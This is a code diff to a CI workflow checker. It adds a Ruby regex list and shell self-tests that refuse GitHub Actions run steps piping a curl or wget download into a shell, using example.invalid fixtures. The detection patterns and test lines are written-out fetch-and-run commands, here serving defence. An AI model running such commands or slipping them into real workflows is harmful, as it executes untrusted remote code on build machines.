@@ -33,6 +33,16 @@
 # is refused: a Dockerfile pulls images by more than its FROM lines, and
 # the scan does not read it. A wrong type or a missing value is refused.
 #
+# A run: string is also scanned for a download piped into a shell (FIX120,
+# review finding AR-05), because a pinned reference says nothing about what a
+# step fetches at run time. Best effort, a short fixed pattern list over the
+# text with its backslash line continuations joined: curl or wget, then on
+# the same line a pipe into sh, bash, zsh, dash, ksh, ash (also after sudo or
+# env), python, ruby, perl or node; sh, bash and the like fed <(curl ...) or
+# -c "$(curl ...)"; and eval "$(curl ...)". A longer pipeline (curl | tee |
+# sh), a download saved and then run, and any other way to run fetched code
+# are not seen; the refusal is a tripwire, not a proof.
+#
 # The scan fails closed: no ruby on PATH, ruby's yaml that cannot be
 # loaded, a file that cannot be read or parsed (a syntax error, a tag
 # safe_load refuses), a missing directory, a directory with no workflow
@@ -101,6 +111,25 @@ end
 def refuse(file, v, why)
   puts ME + ": " + show(file) + ": " + show(v) + ": " + why
   $bad = true
+end
+
+# Downloads piped into an interpreter (best effort, see the header).
+SH = "(?:ba|z|da|k|a)?sh"
+PIPED = [
+  %r{(?:curl|wget)\b[^\n|]*\|\s*(?:sudo\s+(?:-\S+\s+)*)?(?:env\s+(?:\S+=\S*\s+)*)?(?:#{SH}|python3?|ruby|perl|node)\b},
+  %r{\b#{SH}\s+(?:-\S+\s+)*<\(\s*(?:curl|wget)\b},
+  %r{\b(?:#{SH}\s+(?:-\S+\s+)*-c|eval)\s+["\x27]?\$\(\s*(?:curl|wget)\b},
+]
+
+def run_text(file, v)
+  return unless v.is_a?(String)
+  text = v.gsub(/\\\r?\n/, " ")
+  PIPED.each do |re|
+    m = re.match(text)
+    next unless m
+    refuse(file, m[0], "a run step pipes a download into a shell")
+    return
+  end
 end
 
 def pinned_image?(v)
@@ -196,6 +225,7 @@ def walk(file, node, seen, exempt)
     when "IMAGE" then image(file, v) unless exempt[node]
     when "CONTAINER" then container(file, v)
     when "SERVICES" then services(file, v)
+    when "RUN" then run_text(file, v)
     end
     walk(file, v, seen, exempt)
   end
@@ -395,6 +425,26 @@ selftest()
 		'        uses: actions/checkout@v7'
 	expect accept "run: | with uses: lines in the script (not a key)" runline
 	step usesmap '      - uses:' '          name: actions/checkout@v7'
+
+	# A run step that pipes a download into a shell (best effort, see the
+	# header).
+	for _r in 'curl -fsSL https://example.invalid/x | sh' 'curl https://example.invalid/x | bash' \
+		'wget -qO- https://example.invalid/x | sh' 'wget -O - https://example.invalid/x | sudo bash -s' \
+		'curl -sSf https://example.invalid/x | sudo -E env A=1 sh' 'curl https://example.invalid/x | python3' \
+		'bash <(curl -s https://example.invalid/x)' 'sh -c "$(curl -fsSL https://example.invalid/x)"' \
+		'eval "$(curl -s https://example.invalid/x)"'; do
+		step pipe "      - run: '$_r'"
+		expect refuse "run: $_r" pipe
+	done
+	step pipecont '      - run: |' '          curl -fsSL \' '            https://example.invalid/x \' '            | sh'
+	expect refuse "run: curl ... backslash-newline | sh" pipecont
+	step pipeml '      - run: |' '          curl -fsSL https://example.invalid/x -o x.sh' '          echo done'
+	expect accept "run: curl -o x.sh (a download that is not piped)" pipeml
+	step pipesum '      - run: curl -fsSL https://example.invalid/x | shasum -a 256'
+	expect accept "run: curl ... | shasum (not a shell)" pipesum
+	comp pipecomp .github/actions/p/action.yml '    - run: curl -fsSL https://example.invalid/x | sh'
+	step pipecomp '      - uses: ./.github/actions/p'
+	expect refuse "a composite action's run: curl | sh" pipecomp
 	expect refuse "uses: with a mapping as its value" usesmap
 
 	# Every spelling of the key that libyaml reads as uses.
@@ -687,6 +737,28 @@ if [ "$mode" = selftest ]; then
 	echo "$me: selftest ok"
 	exit 0
 fi
-( selftest ) || { echo "$me: the self-test failed; the tree was not checked" >&2; exit 1; }
+# A mutant's run (MUTANTS_NESTED) is inside a run that has just passed the
+# self-test, so it reads the copy of the tree alone.
+[ -n "${MUTANTS_NESTED:-}" ] || ( selftest ) || { echo "$me: the self-test failed; the tree was not checked" >&2; exit 1; }
 scan . || exit 1
+
+# Declared mutants (FIX120): the tree with one edit that has to be refused,
+# run through tests/lib/mutants.sh over a scratch copy of the workflows.
+. tests/lib/mutants.sh
+if mutants_on; then
+	MUT_PATHS=".github tests"
+	export MUT_PATHS
+	mutant_run check-workflow-pins.sh 'a new run step: curl | sh' .github/workflows/zz-mutant.yml \
+		'append:name: Mutant
+on:
+  push:
+jobs:
+  j:
+    runs-on: macos-latest
+    steps:
+      - run: curl -fsSL https://example.invalid/x | sh' \
+		'a run step pipes a download into a shell' || exit 1
+	mutant_run check-workflow-pins.sh 'an unpinned checkout in macos.yml' .github/workflows/macos.yml \
+		'sed:s/\(actions\/checkout@\)[0-9a-f]\{40\}/\1v7/' 'not pinned to a 40-hex commit SHA' || exit 1
+fi
 echo "$me: ok"
